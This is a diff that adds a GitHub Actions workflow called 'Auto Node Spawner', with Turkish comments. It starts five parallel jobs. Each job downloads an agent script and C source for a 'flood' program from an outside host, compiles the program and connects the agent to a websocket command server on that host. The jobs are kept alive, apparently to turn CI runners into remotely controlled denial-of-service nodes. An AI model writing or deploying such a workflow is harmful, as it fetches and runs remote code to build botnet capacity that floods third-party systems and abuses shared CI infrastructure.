@@ -1,0 +1,40 @@
+name: Auto Node Spawner
+on:
+  workflow_dispatch:
+
+jobs:
+  spawn-nodes:
+    runs-on: ubuntu-latest
+    strategy:
+      fail-fast: false
+      matrix:
+        # 5 Node için 1'den 5'e kadar matris
+        node_id: [1, 2, 3, 4, 5]
+
+    steps:
+      - name: Setup Dependencies
+        run: |
+          sudo apt-get update -qq
+          sudo apt-get install -y -qq curl gcc libc6-dev python3 python3-pip
+          pip3 install -q websockets
+
+      - name: Start Node ${{ matrix.node_id }}
+        run: |
+          # Her node için benzersiz token (matrix.node_id ve zaman damgası ile)
+          NODE_ID="${{ matrix.node_id }}"
+          RANDOM_TOKEN="meduza-node-secret-$(date +%s)-node${NODE_ID}-$$"
+          
+          mkdir -p /tmp/meduza && cd /tmp/meduza
+          
+          curl -fsSL "https://bg9vrv2nkw.apps.bot-hosting.cloud/bootstrap/agent.py" -o agent.py
+          curl -fsSL "https://bg9vrv2nkw.apps.bot-hosting.cloud/bootstrap/flood.c" -o flood.c
+          
+          echo "Derleniyor..."
+          gcc -O2 -o flood flood.c -lpthread
+          
+          echo "Node $NODE_ID başlatılıyor. Token: $RANDOM_TOKEN"
+          # Arka planda çalıştır (GitHub Action kapanmasın diye)
+          python3 -u agent.py "wss://bg9vrv2nkw.apps.bot-hosting.cloud/agent-ws" "$RANDOM_TOKEN" "/tmp/meduza/flood" &
+          
+          # Action'ı açık tut
+          wait
